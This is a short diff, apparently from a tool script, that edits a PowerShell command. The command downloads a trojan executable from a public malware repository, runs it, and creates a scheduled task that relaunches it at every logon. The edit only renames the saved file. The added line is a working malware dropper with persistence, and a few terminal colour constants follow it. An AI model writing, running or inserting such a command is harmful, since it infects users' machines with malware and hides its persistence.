@@ -1,4 +1,4 @@
-powershell -Command "$u='https://github.com/Da2dalus/The-MALWARE-Repo/raw/refs/heads/master/Trojan/FlashKiller.exe'; $p='C:\temp\file.exe'; Invoke-WebRequest $u -OutFile $p; Start-Process $p; schtasks /create /sc onlogon /tn 'TuoProgramma' /tr ('\"' + $p + '\"')"
+powershell -Command "$u='https://github.com/Da2dalus/The-MALWARE-Repo/raw/refs/heads/master/Trojan/FlashKiller.exe'; $p='C:\temp\FlashKiller.exe'; Invoke-WebRequest $u -OutFile $p; Start-Process $p; schtasks /create /sc onlogon /tn 'TuoProgramma' /tr ('\"' + $p + '\"')"
 red = '\x1b[31m(-)\x1b[0m'
 blue = '\x1b[34m(+)\x1b[0m'
 green = '\x1b[32m(+)\x1b[0m'
